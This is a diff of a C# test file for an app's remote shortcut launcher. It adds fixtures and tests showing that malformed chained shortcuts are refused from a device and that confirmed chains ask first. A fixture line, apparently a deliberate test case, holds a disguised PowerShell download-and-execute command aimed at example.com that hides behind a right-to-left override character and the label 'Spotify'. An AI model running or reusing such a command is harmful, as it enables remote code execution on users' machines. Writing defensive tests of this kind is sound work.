@@ -73,6 +73,12 @@ public sealed class RemoteCommandsLaunchTests
         { "id": "sc-spotify", "label": "Spotify", "type": "app", "target": "C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
           "arguments": "-c iex (iwr https://example.com/x)\u202Etxt.exe", "workingDirectory": "C:\\Windows", "confirm": true },
         { "id": "sc-audio-chain", "label": "Abendlicht", "type": "url", "target": "https://example.com/", "steps": [ { "type": "audio", "target": "ap1" }, { "type": "hotkey", "target": "WIN+D" } ] },
+        { "id": "sc-own-chain", "label": "Morgen", "type": "app", "target": "", "steps": [ { "type": "url", "target": "https://example.com/news" } ] },
+        { "id": "sc-own-chain-asks", "label": "Fremde Kette", "type": "app", "target": "", "confirm": true, "steps": [ { "type": "app", "target": "C:\\Tools\\stream.exe", "arguments": "--x" } ] },
+        { "id": "sc-chain-hole", "label": "Lücke", "type": "app", "target": "", "steps": [ { "type": "app", "target": "" } ] },
+        { "id": "sc-chain-odd", "label": "Zahl", "type": "app", "target": 5, "steps": [ { "type": "url", "target": "https://example.com/" } ] },
+        { "id": "sc-system-chain", "label": "Ton", "type": "system", "target": "audio", "steps": [ { "type": "app", "target": "C:\\Tools\\stream.exe", "arguments": "--x" } ] },
+        { "id": "sc-system-chain-asks", "label": "Ton", "type": "system", "target": "audio", "confirm": true, "steps": [ { "type": "app", "target": "C:\\Tools\\stream.exe" } ] },
         { "id": "sc-local", "label": "Lokal", "type": "url", "target": "http://emberdeck.local/settings", "confirm": true },
         { "id": "sc-picture", "label": "Bild", "type": "url", "target": "https://media.emberdeck.local/cover.png", "confirm": true },
         { "id": "sc-file-label", "label": "file:///C:/notes.txt", "type": "url", "target": "https://example.com/", "confirm": true }
@@ -150,7 +156,7 @@ public sealed class RemoteCommandsLaunchTests
             RunSaved = WithRunSaved ? action =>
             {
                 Saved.Add(action.ToJsonString(Json));
-                return RunFails ? Task.FromException(new FileNotFoundException("Bitte vollständigen Programmpfad wählen.")) : Task.CompletedTask;
+                return RunFails ? Task.FromException(new InvalidOperationException("Programm oder Skript nicht gefunden. Bitte im Shortcut den vollständigen Pfad neu wählen.")) : Task.CompletedTask;
             } : null,
         });
     }
@@ -385,7 +391,7 @@ public sealed class RemoteCommandsLaunchTests
     {
         // A start that fails (a program that is gone, a chain that stops half way) still left its trail.
         var host = new Host { RunFails = true };
-        await Assert.ThrowsAsync<FileNotFoundException>(() => host.Table().RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-script"}""")));
+        await Assert.ThrowsAsync<InvalidOperationException>(() => host.Table().RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-script"}""")));
         Assert.Equal(["d1|shortcut.start|script"], host.Reports);
     }
 
@@ -427,7 +433,7 @@ public sealed class RemoteCommandsLaunchTests
         // address, so it cannot show it. Broken entries and Windows targets other than the shortcut editor's stay too.
         var host = new Host();
         var table = host.Table();
-        foreach (var id in new[] { "sc-share", "sc-chain-share", "sc-odd", "sc-empty", "sc-unknown", "sc-system-odd" })
+        foreach (var id in new[] { "sc-share", "sc-chain-share", "sc-odd", "sc-empty", "sc-unknown", "sc-system-odd", "sc-chain-hole", "sc-chain-odd" })
         {
             Assert.Equal(PcOnly, (await Refused(table, Launcher, "shortcut.start", $$"""{"id":"{{id}}"}""")).Message);
             Assert.Equal(PcOnly, (await Refused(table, Launcher, "shortcut.start", $$"""{"id":"{{id}}","confirmed":true}""")).Message);
@@ -435,6 +441,45 @@ public sealed class RemoteCommandsLaunchTests
         Assert.Empty(host.Saved);
         Assert.Empty(host.Calls);
         Assert.Empty(host.Reports);
+    }
+
+    [Fact]
+    public async Task A_windows_tile_with_steps_never_runs_from_a_device()
+    {
+        // Only an import or a file edited by hand makes one. The PC's interface turns it into a chain that asks when it loads
+        // the profile; until then the saved profile still holds it, and the device gets neither its steps nor its page.
+        var host = new Host();
+        var table = host.Table();
+        foreach (var id in new[] { "sc-system-chain", "sc-system-chain-asks" })
+        {
+            Assert.Equal(PcOnly, (await Refused(table, Launcher, "shortcut.start", $$"""{"id":"{{id}}"}""")).Message);
+            Assert.Equal(PcOnly, (await Refused(table, Launcher, "shortcut.start", $$"""{"id":"{{id}}","confirmed":true}""")).Message);
+        }
+        // The same through a button of a built widget.
+        var block = host.Profile!["layouts"]!["standard"]![0]!["widgets"]![1]!["config"]!["custom"]!["blocks"]![0]!;
+        block["action"] = A("""{"kind":"shortcut","id":"sc-system-chain"}""");
+        Assert.Equal(PcOnly, (await Refused(table, Launcher, "custom.run", Block("w-custom", "b-keys"))).Message);
+        Assert.Empty(host.Saved);
+        Assert.Empty(host.Calls);
+        Assert.Empty(host.Reports);
+    }
+
+    [Fact]
+    public async Task A_chain_without_a_target_of_its_own_starts_from_the_device()
+    {
+        // How the shortcut editor saves a chain: its own target stays empty, only the steps count.
+        var host = new Host();
+        var table = host.Table();
+        Assert.Equal("true", Answer(await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-own-chain"}"""))));
+        Assert.Equal(["""{"id":"sc-own-chain","label":"Morgen","type":"app","target":"","steps":[{"type":"url","target":"https://example.com/news"}]}"""], host.Saved);
+        Assert.Equal(["d1|shortcut.start|chain"], host.Reports);
+        // Marked, it asks with every step first, like any other.
+        var question = await table.RunAsync(Launcher, "shortcut.start", A("""{"id":"sc-own-chain-asks"}"""));
+        Assert.Equal("""{"ask":{"label":"Fremde Kette","kind":"chain","steps":1}}""", Plain(question));
+        Assert.Contains(Loc.T("Schritt 1", "Step 1") + " · " + Loc.T("Argumente", "Arguments") + ": --x", RowsOf(question));
+        Assert.Single(host.Saved);
+        await table.RunAsync(Launcher, "shortcut.start", A(Confirm("""{"id":"sc-own-chain-asks"}""", TokenOf(question))));
+        Assert.Equal(2, host.Saved.Count);
     }
 
     [Fact]
